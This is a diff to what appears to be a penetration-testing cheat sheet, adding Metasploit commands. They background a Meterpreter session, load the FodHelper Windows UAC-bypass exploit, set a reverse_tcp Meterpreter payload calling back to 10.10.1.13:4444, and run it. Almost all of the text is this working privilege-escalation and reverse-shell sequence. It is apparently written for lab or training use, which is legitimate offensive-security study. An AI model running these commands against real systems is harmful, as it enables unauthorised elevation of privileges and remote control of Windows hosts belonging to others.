@@ -157,15 +157,26 @@ Seatbelt.exe -group=user
 Seatbelt.exe -group=misc
 exit
 
-# Moves the current Meterpreter session to the background
+# Moves the current Meterpreter session to the background.
 background
 
-# Bring background session to front
+# Bypass Windows UAC protection via the FodHelper Registry Key.
+use exploit/windows/local/bypassuac_fodhelper
+
+# 1 is the current Meterpreter session which is running in the background.
 set SESSION 1
 
 # Set and configure a payload
 set payload windows/meterpreter/reverse_tcp
+
+# Check if the settings are correct:
+# EXITFUNC -> process
+# LPORT -> 4444
+show options
+
 set LHOST 10.10.1.13
+
+# 0 indicates nothing, but the Exploit Target ID.
 set TARGET 0
 exploit 
 
